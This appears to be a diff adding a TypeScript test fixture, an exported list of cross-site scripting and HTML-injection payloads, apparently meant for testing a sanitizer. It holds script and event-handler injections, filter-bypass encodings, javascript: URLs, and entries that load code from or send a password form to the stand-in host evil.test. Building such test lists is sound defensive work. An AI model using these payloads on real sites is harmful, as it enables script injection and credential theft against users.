@@ -1,0 +1,13 @@
+/** What people and pages write to get code into a page. Each one is only words when it stands in a file. */
+export const TRICKS: readonly string[] = [
+  '<script>alert(1)</script>', '</script><script>alert(1)</script>', '</title><script>alert(1)</script>', '</style><script>alert(1)</script>', '--><script>alert(1)</script><!--', ']]><script>alert(1)</script>',
+  '<ScRiPt src=//evil.test/x.js></ScRiPt>', '<script src="https://evil.test/x.js">', '<script/x>alert(1)</script>', '<<script>alert(1)//<</script>', '<scr<script>ipt>alert(1)</scr</script>ipt>', '\u0000<script>alert(1)</script>',
+  '<img src=x onerror=alert(1)>', '<img src="x" onerror="alert(1)">', '<img/src=`x`onerror=alert(1)>', '<svg onload=alert(1)>', '<svg><script>alert(1)</script></svg>', '<svg/onload=alert(1)//', '<body onload=alert(1)>', '<details open ontoggle=alert(1)>',
+  '<iframe src="javascript:alert(1)"></iframe>', '<iframe srcdoc="<script>alert(1)</script>"></iframe>', '<object data="data:text/html,<script>alert(1)</script>"></object>', '<embed src="https://evil.test/x.swf">', '<frameset><frame src="https://evil.test"></frameset>',
+  '<form action="https://evil.test"><input name=password><button>OK</button></form>', '<input autofocus onfocus=alert(1)>', '<select onchange=alert(1)><option>1</option></select>', '<textarea onfocus=alert(1) autofocus>', '<isindex action="javascript:alert(1)">',
+  '<a href="javascript:alert(1)">x</a>', '<a href="data:text/html;base64,PHNjcmlwdD4=">x</a>', '<base href="https://evil.test/">', '<link rel="stylesheet" href="https://evil.test/x.css">', '<meta http-equiv="refresh" content="0;url=https://evil.test">', '<style>@import "https://evil.test/x.css";</style>',
+  '<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=alert(1)&gt;">', '<noscript><p title="</noscript><img src=x onerror=alert(1)>">', '<template><script>alert(1)</script></template>', '<xmp><img src=x onerror=alert(1)></xmp>',
+  '" onmouseover="alert(1)', "' onmouseover='alert(1)", '"><script>alert(1)</script>', "'><img src=x onerror=alert(1)>", '" autofocus onfocus="alert(1)" x="', '`onmouseover=alert(1)', '" style="background:url(https://evil.test/x)', '"/><svg/onload=alert(1)>',
+  'javascript:alert(1)', 'JaVaScRiPt:alert(1)', 'java\tscript:alert(1)', 'java\nscript:alert(1)', ' \u0001javascript:alert(1)', 'javascript&colon;alert(1)', '&#106;avascript:alert(1)', 'vbscript:msgbox(1)', 'data:text/html,<script>alert(1)</script>', '//evil.test/x.js', 'https://user:pass@evil.test/x.png',
+  '[x](javascript:alert(1))', '![x](https://evil.test/x.png)', '<https://evil.test>', '{{name}}', '{{#names}}{{/names}}', '&lt;script&gt;alert(1)&lt;/script&gt;', '\u202E<script>', '{{free text}}<script>alert(1)</script>',
+]
